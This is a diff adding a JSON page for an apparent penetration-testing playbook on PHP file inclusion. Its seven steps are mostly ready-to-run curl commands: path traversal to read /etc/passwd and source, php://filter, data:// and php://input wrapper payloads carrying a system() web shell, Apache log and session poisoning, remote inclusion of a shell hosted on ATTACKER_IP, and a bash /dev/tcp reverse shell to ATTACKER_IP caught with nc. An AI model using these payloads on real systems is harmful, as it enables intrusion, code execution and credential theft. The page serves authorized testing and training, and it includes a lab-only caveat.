@@ -1,0 +1,422 @@
+{
+ "slug": "file-inclusion",
+ "title": "File Inclusion — LFI, RFI & Wrappers",
+ "navTitle": "",
+ "icon": "📂",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 40,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "lfi"
+ ],
+ "description": "file inclusion is a parameter that takes a filename and loads it. The first win is arbitrary file read; the second is code execution through a wrapper, a log, or an uploaded file. LFI is common in PHP applications, and the escalation path is usually `php://filter` to read source, then `php://input`, `data://`, or log poisoning to run code. Treat every read as a lead: configs hold credentials and source code holds the next bug.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "file-inclusion-detect-lfi",
+   "title": "Detect LFI",
+   "rawTitle": "Detect LFI",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-inclusion-01",
+     "n": "01",
+     "title": "Confirm the parameter loads a file",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=/etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=....//....//....//....//etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=index.php\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`root:x:0:0` in the response, or a base64 blob that decodes to source code.",
+      "decision": "`/etc/passwd` reads → Step 02. Traversal is stripped but the parameter still changes the page → Step 03. The parameter is a fixed template name → the page is not LFI.",
+      "next": "Step 02.",
+      "mistake": "adding `.php` when the code appends its own extension. Test the value that makes the server read a file, not the value you wish it read.",
+      "evidence": "the request, the path that worked, and the first lines of the file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-inclusion-02",
+     "n": "02",
+     "title": "Map the traversal depth",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../../etc/passwd\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=/etc/passwd%00\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=....//....//....//etc/passwd\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the shallowest path that still reads the file, and whether a null byte or double-dot trick is accepted.",
+      "decision": "absolute path works → simplest form; keep it. Only relative works → note the depth for later payloads.",
+      "next": "Step 03.",
+      "mistake": "assuming the working directory. Test absolute and several depths; the number of `../` depends on the include path, not on the URL.",
+      "evidence": "the working traversal string and the file it returned."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-enumerate",
+   "title": "Enumerate",
+   "rawTitle": "Enumerate",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-inclusion-03",
+     "n": "03",
+     "title": "Read source with php://filter",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=<FILE>\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/read=convert.base64-encode/resource=../../../../var/www/html/index.php\" | base64 -d\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=php://filter/convert.base64-encode/resource=../../../../etc/php/8.1/apache2/php.ini\" | base64 -d | grep -iE \"allow_url_include|allow_url_fopen|disable_functions\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "readable PHP source with credentials, include paths, and database names; `allow_url_include=On` enables wrappers in Step 04.",
+      "decision": "source reads → search it for credentials and sinks. `allow_url_include` is `Off` → skip `data://` and `php://input`; use log poisoning in Step 05.",
+      "next": "Step 04 or Step 05.",
+      "mistake": "forgetting to decode the base64. The raw response is not source; pipe it through `base64 -d`.",
+      "evidence": "the source file, its path, and the configuration values found."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-inclusion-04",
+     "n": "04",
+     "title": "Execute code through a wrapper",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8%2B&cmd=id\"\ncurl -sS -X POST --data '<?php system($_GET[\"cmd\"]); ?>' \"http://<TARGET_IP>/<PATH>?file=php://input&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=expect://id\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`allow_url_include=On` for `data://` and `php://input`, or the `expect` extension for `expect://`. Confirm it in Step 03 before trying these.",
+      "lookFor": "`uid=` in the response, which proves command execution as the web user.",
+      "decision": "code runs → Step 07 for a stable shell. Wrappers disabled → Step 05.",
+      "next": "Step 05 or Step 07.",
+      "mistake": "sending `php://input` as a GET request with no body. The payload must be the POST body, and the content type must not be stripped.",
+      "evidence": "the wrapper, the payload, and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-inclusion-05",
+     "n": "05",
+     "title": "Poison a log",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log\" | head\ncurl -sS \"http://<TARGET_IP>/<PATH>\" -A '<?php system($_GET[\"cmd\"]); ?>'\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/nginx/access.log&cmd=id\""
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS -b \"PHPSESSID=<COOKIE_VALUE>\" \"http://<TARGET_IP>/<PATH>?file=../../../../var/lib/php/sessions/sess_<COOKIE_VALUE>\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the web user can read a log file that records your input. This writes attacker-controlled text into a system file; use a lab target only.",
+      "lookFor": "your User-Agent string in the log, then `uid=` when the same log is included with `cmd=id`.",
+      "decision": "execution works → Step 07. The log is unreadable → try the session file, `/proc/self/environ`, or an SSH auth log.",
+      "next": "Step 07.",
+      "mistake": "poisoning a log that rotates or is compressed. Confirm the exact path and that your line is still there before including it.",
+      "evidence": "the log path, the poisoned line, and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-inclusion-06",
+     "n": "06",
+     "title": "Test remote file inclusion",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php\npython3 -m http.server 80\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=http://<ATTACKER_IP>/shell.php&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=\\\\\\\\<ATTACKER_IP>\\\\share\\\\shell.php&cmd=id\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a request from the target in your HTTP log, then `uid=` in the response.",
+      "decision": "the target fetches your file and executes it → you have RCE. The target fetches but does not execute → it is including data, not PHP; use Step 04 or Step 05.",
+      "next": "Step 07.",
+      "mistake": "hosting the payload on a port the target cannot reach. Use 80/443 and confirm the target's egress first.",
+      "evidence": "the access log from your server and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-inclusion-07",
+     "n": "07",
+     "title": "Turn LFI into a shell",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=php://input&cmd=id\" --data '<?php system(\"bash -c \\\"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\\\"\"); ?>'\nnc -lvnp <LOCAL_PORT>"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=uname%20-a\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "code execution from Step 04, 05, or 06. Use a harmless command first and keep the session short.",
+      "lookFor": "a reverse connection on your listener, or command output inside the HTTP response.",
+      "decision": "a shell arrives → local enumeration. Only output returns → stay with the web-shell loop and enumerate files, configs, and cron jobs.",
+      "next": "Linux privilege escalation.",
+      "mistake": "using an interactive `bash -i` payload through a wrapper that waits for EOF. Test with `id` first, then use a non-interactive reverse shell if it hangs.",
+      "evidence": "the payload, the listener output, and the `id` of the shell."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "lfi",
+     "tags": [
+      "lfi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "`/etc/passwd` reads",
+       "Read source (Step 03)",
+       "Stop at one file"
+      ],
+      [
+       "Traversal filtered",
+       "Try encoding or `....//` (Step 02)",
+       "Assume LFI is impossible"
+      ],
+      [
+       "Source readable",
+       "Look for credentials and sinks",
+       "Paste the whole file into the report"
+      ],
+      [
+       "`allow_url_include=On`",
+       "Wrapper RCE (Step 04)",
+       "Skip straight to a reverse shell"
+      ],
+      [
+       "Wrappers disabled",
+       "Log poisoning (Step 05)",
+       "Keep retrying `data://`"
+      ],
+      [
+       "RFI works",
+       "Host a shell (Step 06)",
+       "Host on an unreachable port"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Page shows the template, not the file",
+       "Parameter is not included",
+       "Confirm the parameter name"
+      ],
+      [
+       "`include(): failed to open stream`",
+       "Wrong path or disabled wrappers",
+       "Check the depth and `allow_url_include`"
+      ],
+      [
+       "Base64 output is garbage",
+       "Wrong filter chain",
+       "Use `convert.base64-encode` exactly"
+      ],
+      [
+       "`data://` does nothing",
+       "Wrapper disabled",
+       "Use log poisoning or an upload"
+      ],
+      [
+       "Log include shows no `uid=`",
+       "Log not executed or wrong path",
+       "Confirm the log is read as PHP"
+      ],
+      [
+       "Shell connects then dies",
+       "Payload needs a TTY",
+       "Use a non-interactive shell"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The vulnerable parameter and the traversal string that worked.",
+      "Each file read, with the path and the sensitive lines.",
+      "The wrapper or log used for execution, and the command output.",
+      "The shell and its user context.",
+      "Cleanup of any uploaded file or poisoned artefact you created."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man php`, `man curl`.",
+      "PHP wrappers:",
+      "PortSwigger file inclusion:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "file-inclusion-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `php` and `curl`. No target was contacted, so every step is **Documented**. Wrapper availability, log paths, and permissions are environment dependent; Steps 04–07 are **Advanced** or **Conditional** and change or abuse the target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 9
+}
